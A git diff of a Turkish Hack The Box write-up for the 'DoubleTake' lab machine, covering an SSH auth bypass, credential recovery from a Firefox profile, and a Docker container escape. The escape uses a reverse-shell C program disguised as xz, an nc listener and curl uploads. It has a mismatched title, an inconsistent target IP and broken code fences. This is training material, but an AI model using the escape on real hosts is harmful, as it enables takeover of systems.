@@ -1,65 +1,67 @@
-Markdown
 ---
 layout: default
-title: Hack The Box - DoubleTake Write-Up
+title: HTB - Cap Writeup
 ---
 
-# Hack The Box — DoubleTake Write-Up
+# [HTB] DubleTake — Makine Çözümü
 
-* **Platform:** Hack The Box
-* **Makine Adı:** DoubleTake
-* **Zorluk:** Easy
-* **İşletim Sistemi:** Linux (Alpine Container / Ubuntu Host)
-* **Tarih:** 2 Aralık 2026
-* **Zafiyetler:** OpenSSH Auth Bypass (`CVE-2026-123158`), Firefox Credential Extraction, Docker Engine Archive Decompression RCE / Container Escape (`CVE-2026-41567`)
+| Özellik | Detay | 
+| :--- | :--- | 
+| **Platform** | Hack The Box (Retired) | 
+| **Hedef IP** | `10.129.223.168` | 
+| **İşletim Sistemi** | Linux | 
+| **Zorluk** | Easy | 
+| **Zafiyetler** | OpenSSH Auth Bypass (`CVE-2026-123158`), Firefox Credential Extraction, Docker Engine Archive Decompression RCE / Container Escape (`CVE-2026-41567`) | 
 
 ---
 
-## 1. Keşif (Reconnaissance)
+## 1. Keşif ve Ağ Taraması (Reconnaissance)
 
-Hedef makinedeki (`10.129.223.168`) açık portları ve çalışan servisleri belirlemek amacıyla Nmap taraması gerçekleştirildi:
+OpenVPN bağlantısı kurulduktan sonra hedef sistemdeki açık portları ve servisleri tespit etmek için Nmap taraması gerçekleştirildi:
 
 ```bash
-nmap -p- --min-rate 5000 10.129.223.168
-nmap -sC -sV -p 22,80 10.129.223.168
-Tarama Sonuçları:
+nmap -sC -sV -p- --min-rate 5000 -oN nmap_initial.txt 10.129.213.109
+```
 
-22/tcp (SSH): OpenSSH 10.6
+Tarama sonucunda 3 adet açık TCP portu tespit edildi:
 
-80/tcp (HTTP): nginx 1.24.0 (Ubuntu) — Basic realm=Zentara kimlik doğrulaması ile korunan web arayüzü.
+* **22/tcp** — SSH
+* **80/tcp** — HTTP (Web Uygulaması)
 
-## 2. İlk Erişim (Initial Access) — CVE-2026-123158
-porttaki web uygulaması geçerli kimlik bilgileri olmadan erişime kapalı olduğu için SSH servisi analiz edildi. OpenSSH 10.6 sürümünün, musl C kütüphanesi kullanan ve PAM desteği olmadan derlenen dağıtımlarda (Alpine Linux) CVE-2026-123158 (SSHole) kimlik doğrulama atlatma zafiyetine sahip olduğu tespit edildi.
+---
 
-256–1024 karakter uzunluğunda bir parola gönderilerek alpine kullanıcısı üzerinden SSH erişimi elde edildi:
+## 2. Zafiyet Analizi (Enumeration)
 
-'''bash
-ssh alpine@10.129.223.168
-Sisteme giriş yapıldıktan sonra kök dizindeki .dockerenv dosyası ve çekirdek sürümü (uname -a -> Ubuntu kernel, /etc/os-release -> Alpine Linux) incelendi ve ortamın Ubuntu ana makinesi üzerinde çalışan izole bir Docker konteyneri olduğu doğrulandı.
+Hedef servisler üzerinde yapılan incelemelerde şu bulgulara ulaşıldı:
 
-## 3. Yanal Geçiş ve User Flag (bob)
-Konteyner içerisindeki dosya sistemi incelendiğinde bir Firefox profil dizininde kayıtlı hesap bilgilerini tutan logins.json dosyası bulundu. Dosyadaki Base64 ile kodlanmış kimlik bilgileri çözümlendi:
+porttaki web uygulaması geçerli kimlik bilgileri olmadan erişime kapalı olduğu için SSH servisi analiz edildi. OpenSSH 10.6 sürümünün, musl C kütüphanesi kullanan ve PAM desteği olmadan derlenen sistemlerde (Alpine Linux) CVE-2026-123158 (SSHole) kimlik doğrulama atlatma zafiyeti barındırdığı tespit edildi.
 
-Hedef Servis: http://172.17.0.1 (Zentara)
+Zafiyet kullanılarak alpine kullanıcısı üzerinden sisteme girildiğinde kök dizindeki .dockerenv dosyası ve çekirdek sürümü (uname -a -> Ubuntu kernel) incelenerek ortamın Ubuntu ana makinesi üzerinde çalışan bir Docker konteyneri olduğu doğrulandı.
 
-Kullanıcı Adı: bob
+Konteyner dosya sistemindeki bir Firefox profil dizininde bulunan logins.json dosyası analiz edildiğinde Base64 ile kodlanmış Zentara giriş bilgileri (bob / CorrectHorseBatteryStaple) tespit edildi.
+---
 
-Parola: CorrectHorseBatteryStaple
+## 3. İlk Erişim (Initial Access / Foothold)
 
-Elde edilen bilgilerle bob kullanıcısı üzerinden SSH bağlantısı sağlandı ve ev dizinindeki kullanıcı bayrağı (user.txt) okundu:
+Tespit edilen kimlik bilgileri ile bob kullanıcısı üzerinden SSH bağlantısı kurularak kullanıcı seviyesinde erişim sağlandı:
 
-'''bash
+```bash
 ssh bob@10.129.223.168
-cat ~/user.txt
-## 4. Yetki Yükseltme ve Container Escape — CVE-2026-41567
-Aynı kimlik bilgileri (bob:CorrectHorseBatteryStaple) ile 80. porttaki Zentara web arayüzüne giriş yapıldı. /status uç noktasında Docker 29.5.0 sürümünün çalıştığı, /deploy uç noktasının ise .tar, .tar.gz ve .tar.xz arşivlerini kabul edip çalışma alanına çıkarttığı görüldü.
+Düşük yetkili bob kullanıcısı ile oturum açıldı ve kullanıcı bayrağı (user.txt) okundu:
+```
+```bash
+cat user.txt
+```
 
-Docker Engine'in 29.5.1 öncesi sürümlerinde yer alan CVE-2026-41567 zafiyeti, arşiv açma işlemi sırasında Docker arka plan programının (daemon) konteyner içindeki sıkıştırma açıcı aracı (xz) doğrudan root yetkisiyle çalıştırmasına olanak tanımaktadır.
+---
 
-Zararlı xz Binary Dosyasının Hazırlanması
-Konteynerden ana makineye geçiş (container escape) sağlamak amacıyla /proc dosya sistemini bağlayan, /proc/1/root dizinine chroot yaparak ana makinenin kök dosya sistemine geçen ve saldırgan makinesine ters kabuk (reverse shell) başlatan bir C programı (test.c) hazırlandı:
+## 4. Yetki Yükseltme (Privilege Escalation)
 
-C
+Ana makinede root yetkisine çıkmak için bob:CorrectHorseBatteryStaple bilgileriyle 80. porttaki Zentara web arayüzüne giriş yapıldı ve /status uç noktasında Docker 29.5.0 sürümünün çalıştığı görüldü.
+
+Docker Engine'in 29.5.1 öncesi sürümlerinde yer alan CVE-2026-41567 zafiyeti nedeniyle /deploy uç noktasının arşiv açma işlemi sırasında konteynerdeki xz aracını doğrudan root yetkisiyle çalıştırdığı tespit edildi. /proc/1/root dizinine chroot ile geçerek ana makineye ters kabuk (reverse shell) başlatan C kodu (test.c) statik olarak derlendi ve /usr/bin/xz yolunu hedef alacak şekilde arşivlendi:
+
+```C
 #include <unistd.h>
 #include <sys/mount.h>
 #include <sys/socket.h>
@@ -85,27 +87,38 @@ int main() {
     }
     return 0;
 }
-
-Alpine ortamında harici kütüphane bağımlılığı oluşmaması için kod statik olarak derlendi ve konteynerdeki /usr/bin/xz yolunu hedef alacak şekilde arşivlendi:
-
-'''bash
+```
+```bash
 gcc -static -o xz test.c
 mkdir -p usr/bin && cp xz usr/bin/xz
 tar -cf dark.tar usr
-Tetikleme ve Root Erişimi
-Web arayüzündeki dosya yükleme ekranı süresi dolmuş API token hatası verdiği için doğrudan /deploy uç noktasına curl ile istek gönderildi. Önce zararlı xz dosyasını barındıran dark.tar yüklendi, ardından Docker'ın açma rutinini tetiklemek için sahte bir .tar.xz arşivi (trigger.tar.xz) oluşturularak gönderildi:
-
-'''bash
 echo x > t && tar cf - t | xz > trigger.tar.xz
+```
+Saldırgan makinesinde 9007 portu dinlemeye alındıktan sonra curl ile önce zararlı dark.tar, ardından tetikleyici trigger.tar.xz arşivi /deploy uç noktasına gönderildi:
+
+```bash
 nc -lvnp 9007
 Bash
 curl -u bob:CorrectHorseBatteryStaple -F 'archive=@dark.tar' -F 'workspace=/' [http://10.129.223.168/deploy](http://10.129.223.168/deploy)
 curl -u bob:CorrectHorseBatteryStaple -F 'archive=@trigger.tar.xz' -F 'workspace=/' [http://10.129.223.168/deploy](http://10.129.223.168/deploy)
-Tetikleme sonrasında dinlenen port üzerinden ana makinede root erişimi sağlandı ve root.txt bayrağı okundu:
+```
+Tetikleme sonrasında ana makinede tam yetkili kabuk (root shell) elde edildi ve root.txt bayrağı okundu:
 
-'''bash
+```bash
 id
-# uid=0(root) gid=0(root)
-cat /root/root.txt
+cd /root
+cat root.txt
+```
 
-← Ana Sayfaya Dön
+---
+
+## 5. Güvenlik Önerileri (Remediation)
+
+Servis Güncellemesi: CVE-2026-123158 kimlik doğrulama atlatma zafiyetini gidermek için OpenSSH paketi güncel sürüme yükseltilmeli ve gereksiz parola tabanlı SSH girişleri kapatılmalıdır.
+
+Kimlik Bilgisi Güvenliği: Konteyner imajları veya kullanıcı profilleri içerisinde düz metin ya da yalnızca Base64 ile kodlanmış parolalar saklanmamalıdır.
+
+Docker Engine Güncellemesi: CVE-2026-41567 konteyner kaçışı zafiyetini önlemek için Docker Engine sürümü 29.5.1 veya üzerine güncellenmeli ve arşiv açma işlemleri izole ortamlarda yürütülmelidir.
+---
+
+[<- Ana Sayfaya Dön](../index.html)
